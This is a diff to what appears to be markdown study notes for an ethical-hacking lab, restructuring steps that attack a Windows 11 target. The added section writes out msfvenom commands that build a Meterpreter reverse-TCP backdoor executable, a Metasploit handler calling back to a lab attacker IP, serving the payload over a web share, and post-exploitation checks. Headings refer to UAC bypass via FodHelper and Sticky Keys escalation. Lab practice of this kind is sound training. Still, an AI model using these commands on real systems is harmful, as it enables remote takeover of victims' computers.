@@ -132,6 +132,28 @@ cp /home/attacker/Desktop/<malicious file> /var/www/html/share/
 sessions -i 1
 ```
 
+## General step: Create reverse TCP backdoor
+
+```bash
+# Generate reverse TCP backdoor
+msfvenom -p windows/meterpreter/reverse_tcp lhost=10.10.1.13 lport=444 -f exe > /home/attacker/Desktop/<malicious file>
+
+# Launch Metasploit
+msfconsole
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set lhost 10.10.1.13
+set lport 444
+run
+
+# Share by httpd and install/run it on windows 11
+cp /home/attacker/Desktop/<malicious file> /var/www/html/share/
+
+# Check target system information
+sysinfo
+getuid
+```
+
 ## General step: Bypass Windows UAC protection via the FodHelper Registry Key
 
 ```bash
@@ -287,23 +309,7 @@ findstr /E ".log" > log.txt
 ## Escalate Privileges by Bypassing UAC and Exploiting Sticky Keys
 
 ```bash
-# Generate reverse TCP backdoor
-msfvenom -p windows/meterpreter/reverse_tcp lhost=10.10.1.13 lport=444 -f exe > /home/attacker/Desktop/Windows.exe
-
-# Share by httpd and install/run it on windows 11
-cp /home/attacker/Desktop/Windows.exe /var/www/html/share/
-
-# Launch Metasploit
-msfconsole
-use exploit/multi/handler
-set payload windows/meterpreter/reverse_tcp
-set lhost 10.10.1.13
-set lport 444
-run
-
-# Check target system information
-sysinfo
-getuid
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Windows.exe".
 
 # Follow "General step: Bypass Windows UAC protection via the FodHelper Registry Key"
 
